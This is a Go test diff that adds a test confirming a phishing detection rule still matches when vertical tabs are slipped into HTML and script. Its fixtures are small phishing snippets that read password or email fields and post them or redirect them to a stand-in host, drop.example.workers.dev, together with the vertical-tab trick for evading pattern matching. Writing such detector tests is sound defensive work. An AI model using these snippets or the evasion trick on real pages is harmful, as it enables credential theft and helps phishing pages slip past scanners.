@@ -37,3 +37,17 @@ func TestWorkersOwnAPIStaysLinear(t *testing.T) {
 		})
 	}
 }
+
+// Scripts and YARA count a vertical tab as white space, Go patterns do not.
+func TestVerticalTabHidesNoWorkersLogin(t *testing.T) {
+	const send = "fetch('https://drop.example.workers.dev/', {method: 'POST', body: s})</script>"
+	for name, page := range map[string]string{
+		"field made by script": "<script>i.name =\v'password'; " + send,
+		"field read by script": "<form action=/login><input type=password id=p></form><script>s = p.\vvalue; " + send,
+		"redirect":             "<input type=email id=e><script>location.href =\v'https://drop.example.workers.dev/?e=' + e.value</script>",
+	} {
+		if MatchRefuted("phishing_credential_exfil", []byte(page)) {
+			t.Errorf("%s: match refuted", name)
+		}
+	}
+}
